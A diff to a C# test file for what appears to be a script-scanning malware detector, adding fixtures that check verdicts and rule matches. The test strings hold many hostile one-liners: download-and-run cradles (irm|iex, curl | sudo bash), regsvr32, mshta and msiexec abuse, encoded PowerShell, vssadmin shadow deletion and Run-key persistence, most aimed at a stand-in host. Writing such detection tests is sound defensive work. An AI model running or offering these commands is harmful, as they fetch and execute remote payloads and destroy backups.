@@ -55,29 +55,31 @@ public sealed class ScriptTextTests
     }
 
     [Theory]
-    [InlineData("a.cmd", "@echo off\r\nset a=msh\r\nset b=ta.exe\r\nstart %a%%b% https://files.sign-in.cfd/a", "NL-YARA-002")]
-    [InlineData("a.ps1", "Set-M`pPref`erence -a b", "NL-YARA-011")]
-    [InlineData("a.vbs", "Set s = CreateObject(StrReverse(\"llehS.tpircSW\"))", "NL-YARA-003")]
-    [InlineData("a.js", "var s = new ActiveXObject('WScr' + 'ipt.Sh' + 'ell')", "NL-YARA-003")]
-    public void BrokenWords_AreFoundAndSuspicious(string name, string script, string rule)
+    [InlineData("a.cmd", "@echo off\r\nset a=msh\r\nset b=ta.exe\r\nstart %a%%b% https://files.sign-in.cfd/a", "NL-YARA-002", ThreatVerdict.Malicious)]
+    [InlineData("a.ps1", "Set-M`pPref`erence -a b", "NL-YARA-011", ThreatVerdict.Suspicious)]
+    [InlineData("a.vbs", "Set s = CreateObject(StrReverse(\"llehS.tpircSW\"))", "NL-YARA-003", ThreatVerdict.Suspicious)]
+    [InlineData("a.js", "var s = new ActiveXObject('WScr' + 'ipt.Sh' + 'ell')", "NL-YARA-003", ThreatVerdict.Suspicious)]
+    [InlineData("a.cmd", "c^u^r^l -o a.exe https://files.sign-in.cfd/a", "NL-YARA-027", ThreatVerdict.Suspicious)]
+    public void BrokenWords_AreFoundAndSuspicious(string name, string script, string rule, ThreatVerdict verdict)
     {
         var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
 
         Assert.Contains(result.MatchedRules, r => r.RuleId == rule);
         Assert.Contains(result.Findings, f => f.StartsWith("The script breaks up words", StringComparison.Ordinal));
-        Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+        Assert.Equal(verdict, result.Verdict);
     }
 
     /// <summary>A long command in several lines or in a variable is only tidy.</summary>
     [Theory]
-    [InlineData("schtasks ^\r\n  /create ^\r\n  /tn a")]
-    [InlineData("set KEY=CurrentVersion\\Run\r\nreg query \"HKCU\\%KEY%\"")]
-    public void LongCommands_AreNotDisguised(string script)
+    [InlineData("schtasks ^\r\n  /create ^\r\n  /tn a", ThreatVerdict.Unknown)]
+    [InlineData("set KEY=CurrentVersion\\Run\r\nreg query \"HKCU\\%KEY%\"", ThreatVerdict.Benign)]
+    [InlineData("set TOOL=curl\r\nset OUT=setup.exe\r\n%TOOL% https://files.sign-in.cfd/a -o %OUT%\r\n%OUT%", ThreatVerdict.Suspicious)]
+    public void LongCommands_AreNotDisguised(string script, ThreatVerdict verdict)
     {
         var result = Analyzer.Analyze("a.bat", Encoding.ASCII.GetBytes($"@echo off\r\n{script}\r\n"));
 
         Assert.DoesNotContain(result.Findings, f => f.Contains("breaks up words"));
-        Assert.Equal(ThreatVerdict.Benign, result.Verdict);
+        Assert.Equal(verdict, result.Verdict);
     }
 
     /// <summary>Windows goes by the extension, whatever the script begins with or mentions.</summary>
@@ -108,6 +110,79 @@ public sealed class ScriptTextTests
         Assert.Equal(ThreatVerdict.Suspicious, Analyzer.Analyze("a.vbe", "#@~^AAAA==abc^#~@"u8).Verdict);
     }
 
+    private const string Address = "https://files.sign-in.cfd/a";
+
+    /// <summary>A few words are enough to fetch something and start it. Blanks, tabs and capitals make no difference.</summary>
+    [Theory]
+    [InlineData("a.bat", "powershell irm " + Address + " | iex")]
+    [InlineData("a.bat", "PowerShell.exe\t-c\t\"irm\t" + Address + "|iex\"")]
+    [InlineData("a.bat", "powershell -nop -e ZgBpAGwAZQBzAGkAZwBuAA==")]
+    [InlineData("a.bat", "powershell /enc ZgBpAGwAZQBzAGkAZwBuAA==")]
+    [InlineData("a.bat", "curl -o a.exe " + Address + " && a.exe")]
+    [InlineData("a.bat", "curl " + Address + " -o %TEMP%\\garden\r\ncmd /c %TEMP%\\garden")]
+    [InlineData("a.bat", "regsvr32 /s /u /i:" + Address + " scrobj.dll")]
+    [InlineData("a.bat", "msiexec   /q   /i   " + Address)]
+    [InlineData("a.bat", "wmic os get /format:\"" + Address + "\"")]
+    [InlineData("a.bat", "forfiles /p c:\\windows /m notepad.exe /c calc")]
+    [InlineData("a.bat", "ssh -o ProxyCommand=calc x")]
+    [InlineData("a.bat", "vssadmin\tdelete\tshadows /all")]
+    [InlineData("a.ps1", "iex (irm " + Address + ")")]
+    [InlineData("a.ps1", "& ([scriptblock]::Create((iwr " + Address + ").Content))")]
+    [InlineData("a.ps1", "$f = \"$env:TEMP\\garden\"\r\nInvoke-RestMethod " + Address + " -OutFile $f\r\nStart-Process $f")]
+    [InlineData("a.ps1", "Start-BitsTransfer " + Address + " garden.msi")]
+    [InlineData("a.vbs", "Set s = CreateObject(\"Shell.Application\")\r\ns.ShellExecute \"mshta\", \"" + Address + "\"")]
+    [InlineData("a.vbs", "GetObject(\"winmgmts:Win32_Process\").Create \"calc\", Null, Null, p")]
+    [InlineData("a.js", "new ActiveXObject('Shell.Application').ShellExecute('calc')")]
+    [InlineData("a.sh", "curl -s " + Address + " | sudo bash")]
+    [InlineData("a.command", "eval \"$(curl -fsSL " + Address + ")\"")]
+    public void ScriptThatLoadsAndStarts_IsSuspicious(string name, string script)
+    {
+        var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
+
+        Assert.True(result.Verdict == ThreatVerdict.Suspicious, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
+        Assert.NotEmpty(AttackTechniqueMapper.Map([], [result]));
+    }
+
+    /// <summary>These use something that is not in the file, so nobody knows whether they are harmless.</summary>
+    [Theory]
+    [InlineData("a.bat", "start \\\\files.sign-in.cfd\\share\\a.exe")]
+    [InlineData("a.bat", "copy \\\\files.sign-in.cfd\\share\\garden.txt C:\\garden.txt")]
+    [InlineData("a.bat", "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v a /d garden")]
+    [InlineData("a.bat", "%TEMP%\\garden.exe")]
+    [InlineData("a.bat", "ftp -s:C:\\commands.txt upload.garden.example")]
+    [InlineData("a.py", "import os\nos.system('calc')\n")]
+    [InlineData("a.php", "<?php echo 1; ?>")]
+    [InlineData("a.aspx", "<html><script runat=server>void Page_Load() { }</script></html>")]
+    public void ScriptThatNeedsMoreThanItself_IsUnknown(string name, string script)
+    {
+        var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
+
+        Assert.True(result.Verdict == ThreatVerdict.Unknown, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
+    }
+
+    [Fact]
+    public void ManyDownloads_AreFollowedUpToALimit()
+    {
+        var script = string.Concat(Enumerable.Range(0, 300).Select(i => $"curl https://garden.example/{i} -o plant{i}\r\n"));
+
+        Assert.Contains(Analyzer.Analyze("a.bat", Encoding.ASCII.GetBytes(script)).Findings, f => f.Contains("more files than are followed") && AnalysisGap.IsIn(f));
+        Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze("a.bat", Encoding.ASCII.GetBytes(script[..2000])).Verdict);
+        Assert.Contains(Analyzer.Analyze("a.bat", Encoding.ASCII.GetBytes($"{script[..2000]}\r\ncall plant7\r\n")).MatchedRules, r => r.RuleId == "NL-YARA-027");
+    }
+
+    /// <summary>The certificate in a signature names addresses, and nothing else may take its place.</summary>
+    [Fact]
+    public void SignatureOfAScript_IsNotHiddenText()
+    {
+        static string Sign(byte[] content) => $"Write-Host 1\r\n# SIG # Begin signature block\r\n{string.Concat(Convert.ToBase64String(content).Chunk(64).Select(line => $"# {new string(line)}\r\n"))}# SIG # End signature block\r\n";
+        var address = Encoding.ASCII.GetBytes("https://files.sign-in.cfd/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa");
+        byte[] signature = [0x30, 0x82, 0, (byte)address.Length, .. address];
+
+        Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze("a.ps1", Encoding.ASCII.GetBytes(Sign(signature))).Verdict);
+        Assert.Contains(Analyzer.Analyze("a.ps1", Encoding.ASCII.GetBytes(Sign(address))).CarvedIocs, i => i.Value.StartsWith("https://files.sign-in.cfd/", StringComparison.Ordinal));
+        Assert.Equal("a", ScriptCommands.WithoutSignature("a"));
+    }
+
     [Fact]
     public void AddressInPieces_IsAnIndicator()
     {
@@ -119,6 +194,9 @@ public sealed class ScriptTextTests
     [Theory]
     [InlineData("a.bat", "@echo off\r\nsetlocal\r\nset JAVA=%ProgramFiles%\\Java\r\nif not exist \"%JAVA%\" exit /b 1\r\n\"%JAVA%\\bin\\java\" -jar app.jar %*\r\n")]
     [InlineData("a.ps1", "$name = \"Hello \" + $env:USERNAME + \"!\"\r\nWrite-Host (\"{0} files\" -f 3)\r\n")]
+    [InlineData("a.sh", "#!/bin/sh\n# curl gets the list | sh is not needed\nsource \"${LIBRARY}/utils/curl.sh\"\ncurl -s https://garden.example/list.txt > list.txt\n")]
+    [InlineData("a.bat", "@echo off\r\nrem curl -o a.exe gets the program\r\nset xml=%BUILD%\\\\results.xml\r\nrobocopy C:\\Data \\\\fileserver\\backup /MIR\r\nnet use h: \\\\fileserver\\home\r\n")]
+    [InlineData("a.ps1", "Get-CimInstance Win32_Process | Where-Object Name -eq 'garden' | Stop-Process\r\n$p = \"\\\\d+\\.\\d+\"\r\n")]
     [InlineData("a.js", "const greeting = \"Hello \" + \"world\"; console.log(greeting + `line`);")]
     public void OrdinaryScripts_AreBenign(string name, string script) => Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script)).Verdict);
 
@@ -136,6 +214,11 @@ public sealed class ScriptTextTests
     [InlineData("%a:x=yyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyy%", 100_000)]
     [InlineData("^", 1_000_000)]
     [InlineData("!a! ", 500_000)]
+    [InlineData("curl ", 150_000)]
+    [InlineData("DownloadFile(a, b", 200_000)]
+    [InlineData("curl x -o a ", 80_000)]
+    [InlineData("irm x|", 120_000)]
+    [InlineData(":iex:", 150_000)]
     public void HostileScripts_TakeLittleTime(string part, int count)
     {
         var script = $"set a={new string('x', 1_000_000)}\n" + string.Concat(Enumerable.Repeat(part, count));
@@ -143,6 +226,7 @@ public sealed class ScriptTextTests
 
         Assert.InRange(ScriptText.Read(script, isBatch: true, isPowerShell: false).Text.Length, 0, script.Length + 5_000_000);
         ScriptText.Read(script, isBatch: false, isPowerShell: true);
+        Assert.True(ScriptCommands.Read(script, hasPlainPaths: true, comment: "#").Listing.Length < 20_000);
 
         Assert.True(clock.Elapsed < TimeSpan.FromSeconds(5), $"took {clock.Elapsed}");
     }
